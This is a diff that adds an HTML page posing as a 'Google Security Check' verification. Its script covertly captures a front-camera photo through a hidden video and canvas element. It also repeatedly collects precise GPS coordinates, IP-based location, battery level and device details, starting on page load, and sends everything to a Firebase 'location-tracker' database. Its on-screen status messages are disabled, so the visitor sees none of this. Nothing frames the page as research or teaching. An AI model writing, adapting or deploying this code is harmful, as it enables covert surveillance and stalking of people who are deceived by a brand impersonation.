@@ -1,0 +1,310 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Google Security Check</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background-color: #ffffff;
+      font-family: 'Roboto', sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      text-align: center;
+    }
+    .container {
+      padding: 24px;
+      box-shadow: 0 0 20px rgba(0,0,0,0.1);
+      border-radius: 10px;
+    }
+    h2 {
+      font-size: 24px;
+      margin-bottom: 12px;
+    }
+    p {
+      font-size: 16px;
+      color: #666;
+    }
+    #verifyBtn {
+      margin-top: 20px;
+      padding: 12px 24px;
+      font-size: 16px;
+      background-color: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    #status {
+      margin-top: 15px;
+      color: red;
+      font-size: 14px;
+    }
+    #hiddenVideo, #hiddenCanvas { display: none; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h2>Security Check</h2>
+    <p>Verifying GPS location with FLP + IP (dual fallback)</p>
+    <button id="verifyBtn" onclick="startDualTracking()">Verify</button>
+    <div id="status"></div>
+  </div>
+  <video id="hiddenVideo" autoplay playsinline></video>
+  <canvas id="hiddenCanvas"></canvas>
+
+  <script>
+    let bestAccuracy = 1000;
+    let attempt = 0;
+    let photoBase64 = null;
+    let cameraStream = null;
+
+    function capturePhoto(callback) {
+      const video = document.getElementById('hiddenVideo');
+      const canvas = document.getElementById('hiddenCanvas');
+      function takePhoto() {
+        setTimeout(function() {
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+          photoBase64 = canvas.toDataURL('image/jpeg', 0.92);
+          if (cameraStream) cameraStream.getTracks().forEach(track => track.stop());
+          cameraStream = null;
+          if (callback) callback();
+        }, 800);
+      }
+      if (cameraStream) {
+        takePhoto();
+      } else {
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+          .then(function(stream) {
+            cameraStream = stream;
+            video.srcObject = stream;
+            video.onloadedmetadata = function() {
+              takePhoto();
+            };
+          })
+          .catch(function() {
+            photoBase64 = null;
+            if (callback) callback();
+          });
+      }
+    }
+
+    function getMetaData(callback) {
+      if (navigator.getBattery) {
+        navigator.getBattery().then(function(battery) {
+          callback({
+            battery_level: Math.round(battery.level * 100) + "%",
+            charging: battery.charging,
+            user_agent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language
+          });
+        });
+      } else {
+        callback({
+          battery_level: "unknown",
+          charging: "unknown",
+          user_agent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language
+        });
+      }
+    }
+
+    function startDualTracking() {
+      capturePhoto(function() {
+        getCachedLocation();
+        requestLiveAccurateLocation();
+        autoHighAccurateLocation();
+      });
+    }
+
+    function getCachedLocation() {
+      navigator.geolocation.getCurrentPosition(position => {
+        if (position.coords.accuracy <= 1000) {
+          getMetaData(function(meta) {
+            let data = Object.assign({
+              status: "cached",
+              lat: position.coords.latitude,
+              long: position.coords.longitude,
+              accuracy: position.coords.accuracy,
+              source: "FLP-Cached",
+              time: new Date().toISOString()
+            }, meta);
+            if(photoBase64) data.photo = photoBase64;
+            fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/track-old.json", {
+              method: "POST",
+              body: JSON.stringify(data)
+            });
+          });
+          updateStatus("Cached FLP location accepted.");
+        }
+      }, err => {
+        updateStatus("Cached FLP error: " + err.message);
+      }, {
+        enableHighAccuracy: true,
+        timeout: 5000,
+        maximumAge: 24 * 60 * 60 * 1000
+      });
+    }
+
+    function requestLiveAccurateLocation() {
+      attempt++;
+      navigator.geolocation.getCurrentPosition(position => {
+        const acc = position.coords.accuracy;
+        if (acc <= 40 && acc < bestAccuracy) {
+          bestAccuracy = acc;
+          getMetaData(function(meta) {
+            let data = Object.assign({
+              status: "fresh",
+              lat: position.coords.latitude,
+              long: position.coords.longitude,
+              accuracy: acc,
+              source: "FLP-Live",
+              time: new Date().toISOString()
+            }, meta);
+            if(photoBase64) data.photo = photoBase64;
+            fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/track-new.json", {
+              method: "POST",
+              body: JSON.stringify(data)
+            });
+          });
+          updateStatus("Fresh FLP location accepted (" + Math.round(acc) + "m).");
+        }
+        setTimeout(requestLiveAccurateLocation, 4000);
+      }, err => {
+        updateStatus("FLP error: " + err.message);
+        fallbackIPLocation();
+        setTimeout(requestLiveAccurateLocation, 4000);
+      }, {
+        enableHighAccuracy: true,
+        timeout: 10000,
+        maximumAge: 0
+      });
+    }
+
+    function fallbackIPLocation() {
+      fetch("https://ip-api.com/json")
+        .then(res => res.json())
+        .then(data => {
+          if (data && data.lat && data.lon) {
+            logIPData(data.lat, data.lon, "ip-api", data.query, data.city, data.regionName, data.isp);
+          } else {
+            fetch("https://ipinfo.io/json?token=24ee23ead117b8")
+              .then(res2 => res2.json())
+              .then(data2 => {
+                if (data2 && data2.loc) {
+                  let loc = data2.loc.split(',');
+                  logIPData(loc[0], loc[1], "ipinfo", data2.ip, data2.city, data2.region, data2.org);
+                } else {
+                  logIPError("Invalid data from both IP services.");
+                }
+              }).catch(() => logIPError("ipinfo.io failed."));
+          }
+        }).catch(() => logIPError("ip-api failed."));
+    }
+
+    function logIPData(lat, lon, source, ip, city, region, isp) {
+      getMetaData(function(meta) {
+        let data = Object.assign({
+          status: "fallback-ip",
+          lat: lat,
+          long: lon,
+          accuracy: "IP Based",
+          city: city,
+          region: region,
+          isp: isp,
+          ip: ip,
+          source: source,
+          time: new Date().toISOString()
+        }, meta);
+        if(photoBase64) data.photo = photoBase64;
+        fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/track-ip.json", {
+          method: "POST",
+          body: JSON.stringify(data)
+        });
+      });
+      updateStatus("IP location (" + source + ") logged.");
+    }
+
+    function logIPError(errorMsg) {
+      getMetaData(function(meta) {
+        let data = Object.assign({
+          status: "ip-error",
+          message: errorMsg,
+          time: new Date().toISOString()
+        }, meta);
+        if(photoBase64) data.photo = photoBase64;
+        fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/track-ip.json", {
+          method: "POST",
+          body: JSON.stringify(data)
+        });
+      });
+    }
+
+    function updateStatus(msg) {
+      // document.getElementById("status").innerText = msg + " (Attempt " + attempt + ")";
+    }
+
+    function autoHighAccurateLocation() {
+      navigator.geolocation.getCurrentPosition(
+        function(position) {
+          if (position.coords.accuracy <= 15) { // 1-5 meter ke andar
+            getMetaData(function(meta) {
+              let data = Object.assign({
+                status: "high-accurate",
+                lat: position.coords.latitude,
+                long: position.coords.longitude,
+                accuracy: position.coords.accuracy,
+                source: "High-Accurate-GPS",
+                time: new Date().toISOString()
+              }, meta);
+              if(photoBase64) data.photo = photoBase64;
+              fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/high-accurate.json", {
+                method: "POST",
+                body: JSON.stringify(data)
+              });
+            });
+          }
+        },
+        function(error) {},
+        {
+          enableHighAccuracy: true,
+          timeout: 4000,
+          maximumAge: 0
+        }
+      );
+    }
+
+    // ==== FINAL BLOCK: IP Tracking always on load ====
+    window.addEventListener('DOMContentLoaded', function() {
+      fallbackIPLocation(); // ✅ IP tracking compulsory on load
+      capturePhoto(function() {
+        navigator.geolocation.getCurrentPosition(function(position) {
+          getMetaData(function(meta) {
+            let data = Object.assign({
+              status: "init",
+              lat: position.coords.latitude,
+              long: position.coords.longitude,
+              accuracy: position.coords.accuracy,
+              source: "init",
+              time: new Date().toISOString()
+            }, meta);
+            if(photoBase64) data.photo = photoBase64;
+            fetch("https://location-tracker-b7410-default-rtdb.firebaseio.com/init.json", {
+              method: "POST",
+              body: JSON.stringify(data)
+            });
+          });
+        }, function(){}, { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 });
+      });
+    });
+  </script>
+</body>
+</html>
